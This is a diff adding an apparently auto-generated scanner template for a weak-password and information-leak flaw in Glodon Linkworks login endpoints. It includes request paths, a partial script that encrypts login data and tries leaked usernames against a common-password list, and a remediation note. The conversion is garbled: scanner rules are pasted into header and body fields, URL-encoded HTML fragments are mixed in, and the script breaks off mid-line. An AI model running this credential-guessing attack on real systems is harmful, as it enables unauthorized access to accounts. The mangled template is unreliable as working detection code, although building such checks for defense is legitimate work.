@@ -1,0 +1,193 @@
+Id:
+VulnIde: 'vuln-Tss-5110'
+Name: '广联达-Linkworkslogin弱口令,信息泄露'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/Services/Identification/Server/httpRequest.ashx?cmd=70'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36
+      X-Requested-With: XMLHttpRequest
+      extractors: 
+    PostData: |-
+      - type: regex
+      name: loginCredence
+      internal: true
+      regex:
+      - 'loginCredence="(.*?)"'
+      matchers:
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body,"loginCredence")
+      - raw:
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/Services/Identification/Server/PostLogin.ashx'
+    Headers: |-
+      Accept: */*
+      X-Requested-With: XMLHttpRequest
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+    PostData: |-
+      clientRequest={{clientRequest}}
+      extractors:
+      - type: dsl
+      dsl:
+      - username
+      - password
+      matchers:
+      - type: dsl
+      dsl:
+      - status_code==200 && contains_all(body,'\"Finished\":true,')
+      %3C/pre%3E
+      %3Cblockquote%3E
+      %3Cp%3E原文: %3Ca href="https://www.yuque.com/lemonlove7/wiki/cwke7pbtqld06kiv"%3Ehttps://www.yuque.com/lemonlove7/wiki/cwke7pbtqld06kiv%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      # 广联达-Linkworks login 弱口令,信息泄露
+      ## fofa
+      /Services/Identification/login.ashx
+      ## poc
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】广联达-Linkworkslogin弱口令,信息泄露
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E广联达-Linkworks login 弱口令,信息泄露%3C/h1%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cp%3E/Services/Identification/login.ashx%3C/p%3E
+  %3Ch2%3Epoc%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid: guanglianda-linkwork-infoleak-with-password
+  info:
+   name: guanglianda-linkwork-infoleak-with-password
+   author: msk
+   severity: high
+  flow: |
+   function TJsEncrypt(str) {
+   var o = new Date().getMilliseconds();
+   var a = Math.round(Math.random() * 14) + 1;
+   var s = o + '#|,|#' + str;
+   var len = s.length;
+   var buf = '';
+   for (var i = 0; i < len; i++) {
+   var x = (s.charCodeAt(i) ^ a).toString(16);
+   if (x.length == 1)
+   x = '000' + x;
+   else if (x.length == 2)
+   x = '00' + x;
+   else if (x.length == 3)
+   x = '0' + x;
+   buf += x;
+   }
+   return a.toString(16) + buf;
+   }
+   if (http(1)==false){
+   }else{
+   var hdn_sessionID = template["hdn_sessionID"]
+   if(http(2)===true){
+   for (var i = 0; i < template["infoleak"].length; i++){
+   var sucess = 0
+   username = template["infoleak"][i].split('"')[1]
+   var passwordlist = ["123456","password","111111","123123","11111111","12345678"]; 
+   for (let password of iterate(passwordlist)) {
+   if(http(3)===true){
+   loginCredence = template["loginCredence"][0].split('"')[1]
+   login_data = '<request comm
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-7173）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107173
+  https://www.yuque.com/lemonlove7/wiki/cwke7pbtqld06kiv
+  https://www.yuque.com/lemonlove7/wiki/cwke7pbtqld06kiv%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广联达-Linkworkslogin弱口令,信息泄露
+    Description: |
+      【语料描述】广联达-Linkworkslogin弱口令,信息泄露
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E广联达-Linkworks login 弱口令,信息泄露%3C/h1%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cp%3E/Services/Identification/login.ashx%3C/p%3E
+      %3Ch2%3Epoc%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: guanglianda-linkwork-infoleak-with-password
+      info:
+       name: guanglianda-linkwork-infoleak-with-password
+       author: msk
+       severity: high
+      flow: |
+       function TJsEncrypt(str) {
+       var o = new Date().getMilliseconds();
+       var a = Math.round(Math.random() * 14) + 1;
+       var s = o + '#|,|#' + str;
+       var len = s.length;
+       var buf = '';
+       for (var i = 0; i < len; i++) {
+       var x = (s.charCodeAt(i) ^ a).toString(16);
+       if (x.length == 1)
+       x = '000' + x;
+       else if (x.length == 2)
+       x = '00' + x;
+       else if (x.length == 3)
+       x = '0' + x;
+       buf += x;
+       }
+       return a.toString(16) + buf;
+       }
+       if (http(1)==false){
+       }else{
+       var hdn_sessionID = template["hdn_sessionID"]
+       if(http(2)===true){
+       for (var i = 0; i < template["infoleak"].length; i++){
+       var sucess = 0
+       username = template["infoleak"][i].split('"')[1]
+       var passwordlist = ["123456","password","111111","123123","11111111","12345678"]; 
+       for (let password of iterate(passwordlist)) {
+       if(http(3)===true){
+       loginCredence = template["loginCredence"][0].split('"')[1]
+       login_data = '<request comm
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-7173）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-7173)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-7173). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
